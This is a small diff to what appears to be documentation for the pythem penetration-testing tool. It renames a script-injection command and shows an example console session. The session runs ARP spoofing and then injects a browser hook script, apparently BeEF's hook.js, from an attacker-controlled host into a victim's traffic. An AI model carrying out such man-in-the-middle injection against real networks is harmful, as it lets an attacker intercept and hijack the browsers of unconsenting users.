@@ -74,9 +74,9 @@
   [*] Iptables redefined
   [*] Setting the packet forwarding.
   [+] ARP spoofing initialized.
-  pythem> inject start
+  pythem> redirect start
   [+] Enter the script source: http://192.168.1.6:3000/hook.js
-  [+] Script Injection initialized.
+  [+] Redirect with script injection initialized.
   [+] Injection URL - http://192.168.1.6:80
   [+] Script Injected on:  ('192.168.1.8', 34310)
 ```
